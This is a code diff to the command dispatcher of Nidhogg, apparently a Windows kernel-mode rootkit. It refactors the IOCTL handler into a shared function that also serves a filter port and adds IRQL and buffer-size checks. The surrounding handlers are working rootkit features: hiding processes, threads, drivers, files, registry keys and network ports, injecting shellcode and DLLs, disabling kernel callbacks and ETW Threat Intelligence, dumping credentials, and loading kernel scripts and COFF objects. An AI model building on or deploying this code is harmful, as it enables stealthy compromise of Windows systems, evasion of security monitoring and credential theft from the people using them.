@@ -7,10 +7,10 @@
 /*
 * Description:
 * NidhoggDeviceControl is responsible for handling IOCTLs and returning output to the user via IRPs.
-* Every user communication should go through this function using the relevant IOCTL.
+* IOCTL callers share command validation and execution with the filter port dispatcher.
 *
 * Parameters:
-* @DeviceObject [_Inout_ PDEVICE_OBJECT] -- Not used.
+* @DeviceObject [_Inout_ PDEVICE_OBJECT] -- Driver device used by script execution.
 * @Irp			[_Inout_ PIRP]			 -- The IRP that contains the user data such as SystemBuffer, Irp stack, etc.
 *
 * Returns:
@@ -20,14 +20,51 @@ _Function_class_(DRIVER_DISPATCH)
 _IRQL_requires_max_(DISPATCH_LEVEL)
 _IRQL_requires_same_
 NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP Irp) {
-	NTSTATUS status = STATUS_SUCCESS;
-	SIZE_T len = 0;
-	IrqlGuard guard(PASSIVE_LEVEL);
 	PIO_STACK_LOCATION stack = IoGetCurrentIrpStackLocation(Irp);
 	ULONG inputSize = stack->Parameters.DeviceIoControl.InputBufferLength;
 	ULONG outputSize = stack->Parameters.DeviceIoControl.OutputBufferLength;
+	SIZE_T information = 0;
+	NTSTATUS status = NidhoggDispatchCommand(DeviceObject, stack->Parameters.DeviceIoControl.IoControlCode,
+		Irp->AssociatedIrp.SystemBuffer, inputSize, outputSize,
+		inputSize > outputSize ? inputSize : outputSize, UserMode, &information);
+	Irp->IoStatus.Status = status;
+	Irp->IoStatus.Information = information;
+	IoCompleteRequest(Irp, IO_NO_INCREMENT);
+	return status;
+}
 
-	switch (stack->Parameters.DeviceIoControl.IoControlCode) {
+/*
+* Description:
+* NidhoggDispatchCommand validates and executes a command shared by IOCTL and port callers.
+* Requests above PASSIVE_LEVEL fail before executing pageable or blocking operations.
+*
+* Parameters:
+* @deviceObject -- Driver device used by script execution.
+* @code -- Existing command identifier.
+* @buffer -- Captured request and response storage.
+* @inputSize -- Logical input size.
+* @outputSize -- Logical output size.
+* @capacity -- Allocated buffer capacity.
+* @outputMode -- Provenance of nested output buffers.
+* @information -- Receives the number of result bytes.
+*
+* Returns:
+* @status [NTSTATUS] -- Command execution status.
+*/
+NTSTATUS NidhoggDispatchCommand(PDEVICE_OBJECT deviceObject, ULONG code, PVOID buffer, ULONG inputSize,
+	ULONG outputSize, ULONG capacity, KPROCESSOR_MODE outputMode, SIZE_T* information) {
+	NTSTATUS status = STATUS_SUCCESS;
+	SIZE_T len = 0;
+	if (!information)
+		return STATUS_INVALID_PARAMETER;
+	*information = 0;
+	if (KeGetCurrentIrql() != PASSIVE_LEVEL)
+		return STATUS_INVALID_DEVICE_STATE;
+	if (inputSize > capacity || outputSize > capacity || (!buffer && capacity))
+		return STATUS_INVALID_BUFFER_SIZE;
+	IrqlGuard guard(PASSIVE_LEVEL);
+
+	switch (code) {
 	case IOCTL_PROTECT_UNPROTECT_PROCESS:
 	{
 		if (!Features.ProcessProtection) {
@@ -39,7 +76,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlProcessEntry*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlProcessEntry*>(buffer);
 
 		if (!IsValidPid(data->Pid)) {
 			status = STATUS_INVALID_PARAMETER;
@@ -78,7 +115,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<ProcessType*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<ProcessType*>(buffer);
 
 		switch (*data) {
 			case ProcessType::Protected:
@@ -102,7 +139,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlProcessEntry*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlProcessEntry*>(buffer);
 
 		if (!IsValidPid(data->Pid)) {
 			status = STATUS_INVALID_PARAMETER;
@@ -138,7 +175,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<ULONG*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<ULONG*>(buffer);
 
 		if (!IsValidPid(*data)) {
 			status = STATUS_INVALID_PARAMETER;
@@ -162,7 +199,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlProcessSignature*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlProcessSignature*>(buffer);
 
 		if (!IsValidPid(data->Pid) ||
 			(data->SignatureSigner < PsProtectedSignerNone || data->SignatureSigner > PsProtectedSignerMax) ||
@@ -187,7 +224,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlProcessList*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlProcessList*>(buffer);
 
 		switch (data->Type) {
 			case ProcessType::Protected: {
@@ -196,11 +233,11 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 					status = STATUS_UNSUCCESSFUL;
 					break;
 				}
-				status = NidhoggProcessHandler->ListProtectedProcesses(data) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
+				status = NidhoggProcessHandler->ListProtectedProcesses(data, outputMode) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
 				break;
 			}
 			case ProcessType::Hidden: {
-				status = NidhoggProcessHandler->ListHiddenProcesses(data) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
+				status = NidhoggProcessHandler->ListHiddenProcesses(data, outputMode) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
 				break;
 			}
 			default: {
@@ -229,7 +266,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlThreadEntry*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlThreadEntry*>(buffer);
 
 		if (data->Tid == 0) {
 			status = STATUS_INVALID_PARAMETER;
@@ -266,7 +303,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlThreadEntry*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlThreadEntry*>(buffer);
 
 		if (data->Tid == 0) {
 			status = STATUS_INVALID_PARAMETER;
@@ -307,7 +344,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<ThreadType*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<ThreadType*>(buffer);
 
 		switch (*data) {
 			case ThreadType::Protected:
@@ -331,7 +368,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlThreadList*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlThreadList*>(buffer);
 
 		switch (data->Type) {
 		case ThreadType::Protected: {
@@ -340,11 +377,11 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 				status = STATUS_UNSUCCESSFUL;
 				break;
 			}
-			status = NidhoggThreadHandler->ListProtectedThreads(data) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
+			status = NidhoggThreadHandler->ListProtectedThreads(data, outputMode) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
 			break;
 		}
 		case ThreadType::Hidden: {
-			status = NidhoggThreadHandler->ListHiddenThreads(data) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
+			status = NidhoggThreadHandler->ListHiddenThreads(data, outputMode) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
 			break;
 		}
 		default: {
@@ -375,7 +412,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlFileItem*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlFileItem*>(buffer);
 		if (!data || !data->FilePath) {
 			status = STATUS_INVALID_PARAMETER;
 			break;
@@ -437,7 +474,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<FileType*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<FileType*>(buffer);
 
 		switch (*data) {
 			case FileType::Protected:
@@ -460,7 +497,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlFileList*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlFileList*>(buffer);
 
 		switch (data->Type) {
 		case FileType::Protected: {
@@ -469,7 +506,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 				status = STATUS_UNSUCCESSFUL;
 				break;
 			}
-			status = NidhoggFileHandler->ListProtectedFiles(data) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
+			status = NidhoggFileHandler->ListProtectedFiles(data, outputMode) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
 			break;
 		}
 		default: {
@@ -502,7 +539,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlRegItem*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlRegItem*>(buffer);
 		regItem.Type = data->Type;
 		SIZE_T keyLen = wcslen(data->KeyPath);
 
@@ -561,7 +598,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlRegItem*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlRegItem*>(buffer);
 		regItem.Type = data->Type;
 		SIZE_T keyLen = wcslen(data->KeyPath);
 
@@ -617,7 +654,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<RegItemType*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<RegItemType*>(buffer);
 
 		switch (*data) {
 			case RegItemType::HiddenKey:
@@ -648,8 +685,8 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlRegistryList*>(Irp->AssociatedIrp.SystemBuffer);
-		status = NidhoggRegistryHandler->ListRegistryItems(data) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
+		auto data = static_cast<IoctlRegistryList*>(buffer);
+		status = NidhoggRegistryHandler->ListRegistryItems(data, outputMode) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
 
 		len += outputSize;
 		break;
@@ -670,7 +707,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlPatchedModule*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlPatchedModule*>(buffer);
 		patchedModule.Pid = data->Pid;
 		patchedModule.PatchLength = data->PatchLength;
 		SIZE_T strSize = strlen(data->FunctionName);
@@ -729,7 +766,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlHiddenModuleInfo*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlHiddenModuleInfo*>(buffer);
 		hiddenModule.Hide = data->Hide;
 		hiddenModule.Pid = data->Pid;
 		SIZE_T moduleNameSize = (wcslen(data->ModuleName) + 1) * sizeof(WCHAR);
@@ -774,7 +811,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlHiddenDriverInfo*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlHiddenDriverInfo*>(buffer);
 		SIZE_T driverNameSize = (wcslen(data->DriverName) + 1) * sizeof(WCHAR);
 
 		MemoryAllocator<WCHAR*> driverName(driverNameSize);
@@ -816,7 +853,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlShellcodeInfo*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlShellcodeInfo*>(buffer);
 		shellcodeInfo.Pid = data->Pid;
 
 		if (!IsValidPid(shellcodeInfo.Pid)) {
@@ -906,7 +943,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlDllInfo*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlDllInfo*>(buffer);
 		dllInfo.Pid = data->Pid;
 		dllInfo.Type = data->Type;
 		SIZE_T dllPathSize = strlen(data->DllPath);
@@ -963,7 +1000,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlCallbackList<ObCallback>*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlCallbackList<ObCallback>*>(buffer);
 
 		if (data->Count == 0 && data->Callbacks) {
 			status = STATUS_INVALID_PARAMETER;
@@ -973,7 +1010,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 		switch (data->Type) {
 		case ObProcessType:
 		case ObThreadType: {
-			status = NidhoggAntiAnalysisHandler->ListObCallbacks(data);
+			status = NidhoggAntiAnalysisHandler->ListObCallbacks(data, outputMode);
 			break;
 		}
 		default:
@@ -995,7 +1032,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlCallbackList<PsRoutine>*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlCallbackList<PsRoutine>*>(buffer);
 
 		switch (data->Type) {
 		case PsImageLoadType:
@@ -1003,7 +1040,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 		case PsCreateProcessType:
 		case PsCreateThreadType:
 		case PsCreateThreadTypeNonSystemThread: {
-			status = NidhoggAntiAnalysisHandler->ListPsNotifyRoutines(data);
+			status = NidhoggAntiAnalysisHandler->ListPsNotifyRoutines(data, outputMode);
 			break;
 		}
 		default:
@@ -1024,8 +1061,8 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlCallbackList<CmCallback>*>(Irp->AssociatedIrp.SystemBuffer);
-		status = NidhoggAntiAnalysisHandler->ListRegistryCallbacks(data);
+		auto data = static_cast<IoctlCallbackList<CmCallback>*>(buffer);
+		status = NidhoggAntiAnalysisHandler->ListRegistryCallbacks(data, outputMode);
 
 		if (!NT_SUCCESS(status)) {
 			NidhoggLogger.Error(DRIVER_PREFIX "Failed to list registry callbacks (0x%08X).\n", status);
@@ -1044,7 +1081,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlKernelCallback*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlKernelCallback*>(buffer);
 
 		if (!IsValidKmMemory(data->CallbackAddress)) {
 			status = STATUS_INVALID_PARAMETER;
@@ -1108,14 +1145,14 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			break;
 		}
 
-		auto data = static_cast<IoctlDisabledCallbackList*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlDisabledCallbackList*>(buffer);
 		if (!data) {
 			status = STATUS_INVALID_PARAMETER;
 			break;
 		}
 
-		const SIZE_T capacity = (outputSize - headerSize) / sizeof(IoctlDisabledCallbackEntry);
-		status = NidhoggAntiAnalysisHandler->ListDisabledCallbacks(data, capacity, &len);
+		const SIZE_T entriesCapacity = (outputSize - headerSize) / sizeof(IoctlDisabledCallbackEntry);
+		status = NidhoggAntiAnalysisHandler->ListDisabledCallbacks(data, entriesCapacity, &len);
 		break;
 	}
 
@@ -1131,7 +1168,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<bool*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<bool*>(buffer);
 		status = NidhoggAntiAnalysisHandler->EnableDisableEtwTI(*data);
 
 		if (!NT_SUCCESS(status)) {
@@ -1146,11 +1183,11 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 	case IOCTL_DUMP_CREDENTIALS:
 	{
 		if (outputSize == sizeof(IoctlCredentialsInfoSize)) {
-			auto data = static_cast<IoctlCredentialsInfoSize*>(Irp->AssociatedIrp.SystemBuffer);
+			auto data = static_cast<IoctlCredentialsInfoSize*>(buffer);
 			status = NidhoggMemoryHandler->DumpCredentials(data);
 		}
 		else if (outputSize == sizeof(IoctlCredentialsSize)) {
-			auto data = static_cast<PVOID*>(Irp->AssociatedIrp.SystemBuffer);
+			auto data = static_cast<PVOID*>(buffer);
 
 			if (!data) {
 				status = STATUS_INVALID_PARAMETER;
@@ -1158,14 +1195,25 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			}
 			PVOID credentialsSizeAddress = *data;
 			IoctlCredentialsSize* credentialsSize = static_cast<IoctlCredentialsSize*>(credentialsSizeAddress);
-			status = NidhoggMemoryHandler->GetCredentialsSize(credentialsSize);
+			SIZE_T credentialsCapacity = 1;
+			if (outputMode == KernelMode) {
+				ULONG_PTR start = reinterpret_cast<ULONG_PTR>(buffer);
+				ULONG_PTR address = reinterpret_cast<ULONG_PTR>(credentialsSize);
+				if (address < start || address - start > capacity) {
+					status = STATUS_INVALID_BUFFER_SIZE;
+					break;
+				}
+				credentialsCapacity = (capacity - (address - start)) / sizeof(IoctlCredentialsSize);
+			}
+			status = NidhoggMemoryHandler->GetCredentialsSize(credentialsSize, outputMode,
+				credentialsCapacity);
 
 			if (NT_SUCCESS(status))
 				NidhoggLogger.Info(DRIVER_PREFIX "Dumped credentials size successfully.\n");
 		}
 		else if (outputSize == sizeof(IoctlCredentialsInformation)) {
-			auto data = static_cast<IoctlCredentialsInformation*>(Irp->AssociatedIrp.SystemBuffer);
-			status = NidhoggMemoryHandler->GetCredentials(data);
+			auto data = static_cast<IoctlCredentialsInformation*>(buffer);
+			status = NidhoggMemoryHandler->GetCredentials(data, outputMode);
 
 			if (NT_SUCCESS(status))
 				NidhoggLogger.Info(DRIVER_PREFIX "Dumped credentials successfully.\n");
@@ -1192,7 +1240,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlHiddenPort*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlHiddenPort*>(buffer);
 
 		hiddenPort.Type = data->Type;
 		hiddenPort.Remote = data->Remote;
@@ -1230,9 +1278,9 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlHiddenPorts*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlHiddenPorts*>(buffer);
 
-		if (!NidhoggNetworkHandler->ListHiddenPorts(data)) {
+		if (!NidhoggNetworkHandler->ListHiddenPorts(data, outputMode)) {
 			NidhoggLogger.Error(DRIVER_PREFIX "Failed to list hidden ports.\n");
 			status = STATUS_UNSUCCESSFUL;
 			break;
@@ -1247,7 +1295,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<PortType*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<PortType*>(buffer);
 		NidhoggNetworkHandler->ClearHiddenPortsList(*data);
 		break;
 	}
@@ -1256,12 +1304,12 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 #ifdef NIDHOGG_SCRIPT_ENABLED
 		const ULONG requestHeader = FIELD_OFFSET(IoctlScriptRequest, Source);
 		const ULONG responseHeader = FIELD_OFFSET(IoctlScriptResponse, Text);
-		if (!Irp->AssociatedIrp.SystemBuffer || inputSize < requestHeader ||
+		if (!buffer || inputSize < requestHeader ||
 			outputSize < responseHeader + 1) {
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto request = static_cast<IoctlScriptRequest*>(Irp->AssociatedIrp.SystemBuffer);
+		auto request = static_cast<IoctlScriptRequest*>(buffer);
 		if (request->Version != SCRIPT_ABI_VERSION || request->SourceLength == 0 ||
 			request->SourceLength > SCRIPT_MAX_SOURCE_SIZE ||
 			request->SourceLength != inputSize - requestHeader) {
@@ -1273,8 +1321,8 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			break;
 		}
 		ULONG written = 0;
-		status = ExecuteScript(DeviceObject, request->Source, request->SourceLength,
-			static_cast<IoctlScriptResponse*>(Irp->AssociatedIrp.SystemBuffer),
+		status = ExecuteScript(deviceObject, request->Source, request->SourceLength,
+			static_cast<IoctlScriptResponse*>(buffer),
 			outputSize, &written);
 		len = written;
 #else
@@ -1293,7 +1341,7 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 			status = STATUS_INVALID_BUFFER_SIZE;
 			break;
 		}
-		auto data = static_cast<IoctlCoff*>(Irp->AssociatedIrp.SystemBuffer);
+		auto data = static_cast<IoctlCoff*>(buffer);
 		
 		if (!data->EntryName || 
 			data->DataSize == 0 ||
@@ -1363,15 +1411,13 @@ NTSTATUS NidhoggDeviceControl(_Inout_ PDEVICE_OBJECT DeviceObject, _Inout_ PIRP 
 		break;
 	}
 
-	// IrqlGuard will restore the original IRQL on exit, but ensuring that the IRQL is PASSIVE_LEVEL before calling to IoCompleteRequest.
+	// Restore the caller's IRQL when the shared dispatcher returns.
 	if (KeGetCurrentIrql() != PASSIVE_LEVEL) {
 		guard.SetExitIrql(guard.GetOriginalIrql());
 		guard.SetIrql(PASSIVE_LEVEL, true);
 	}
 
-	Irp->IoStatus.Status = status;
-	Irp->IoStatus.Information = len;
-	IoCompleteRequest(Irp, IO_NO_INCREMENT);
+	*information = len;
 	return status;
 }
 
